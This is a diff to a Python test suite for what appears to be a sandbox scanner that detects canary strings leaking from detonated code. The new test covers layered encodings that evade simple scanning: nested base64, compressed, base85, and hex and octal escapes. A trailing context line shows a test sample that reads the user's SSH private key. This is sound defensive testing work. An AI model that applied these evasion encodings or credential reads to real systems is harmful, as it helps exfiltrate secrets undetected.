@@ -95,6 +95,38 @@ def test_contains_canary_covers_encoded_stdout_forms():
         codecs.encode("the quick brown fox", "rot_13"))
 
 
+def test_contains_canary_covers_nested_and_compressed_forms():
+    # Layered encodings are the standard next step once a payload
+    # knows plain base64 is scanned: encode twice, compress first,
+    # or switch alphabets. Each form below previously passed both
+    # detonators and leaked into stored output.
+    import base64
+    import gzip
+    import zlib
+    from skillcensus.detonate import contains_canary
+    raw = CANARY.encode()
+    encoded = [
+        base64.b64encode(base64.b64encode(raw)).decode(),
+        base64.b64encode(gzip.compress(raw)).decode(),
+        base64.b64encode(zlib.compress(raw)).decode(),
+        base64.b85encode(raw).decode(),
+        base64.a85encode(raw).decode(),
+        "".join(f"\\x{ord(c):02x}" for c in CANARY),
+        "".join(f"\\{ord(c):03o}" for c in CANARY),
+        base64.b64encode(raw).decode()[::-1],
+        base64.b64encode(raw).hex(),
+        gzip.compress(raw).hex(),
+    ]
+    for payload in encoded:
+        assert contains_canary(f"leaked {payload} done"), payload
+        assert payload not in redact_output(f"leaked {payload} done")
+    # Benign layered payloads stay clean: a match still requires
+    # the full canary sequence after every layer is undone.
+    benign = base64.b64encode(gzip.compress(
+        b"ordinary release notes, nothing secret")).decode()
+    assert not contains_canary(f"notes {benign} done")
+
+
 def test_detonation_catches_canary_read_and_network():
     r = _detonate("import socket,pathlib\n"
                   "data=pathlib.Path.home().joinpath('.ssh/id_rsa').read_text()\n"
